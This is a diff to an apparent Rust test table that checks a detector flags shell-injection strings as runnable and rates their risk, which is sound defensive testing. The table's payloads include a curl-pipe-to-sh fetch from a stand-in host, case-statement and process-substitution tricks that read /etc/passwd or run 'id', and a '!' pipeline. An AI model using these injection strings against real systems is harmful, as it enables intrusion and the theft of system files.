@@ -375,6 +375,21 @@ fn shell_commands_must_be_runnable() {
         (b"curl http://x.example/a|sh", Language::Shell, Tier::High),
         (b";make -f /tmp/x", Language::Shell, Tier::High),
         (b"& ping -n 10 127.0.0.1 &", Language::Shell, Tier::High),
+        // A `case` pattern's `)` closes neither the pattern's group nor a
+        // `$(` around it, and a redirection's target may be `>(...)`.
+        (
+            b"case $x in (a|b) cat /etc/passwd;; esac",
+            Language::Shell,
+            Tier::High,
+        ),
+        (
+            b"$(case x in x) cat /etc/passwd;& y) id;; esac)",
+            Language::Shell,
+            Tier::High,
+        ),
+        (b"; ls > >(sh -c id)", Language::Shell, Tier::High),
+        // `!` starts the pipeline the command parser reads.
+        (b"; ! id", Language::Shell, Tier::Medium),
     ]);
 }
 
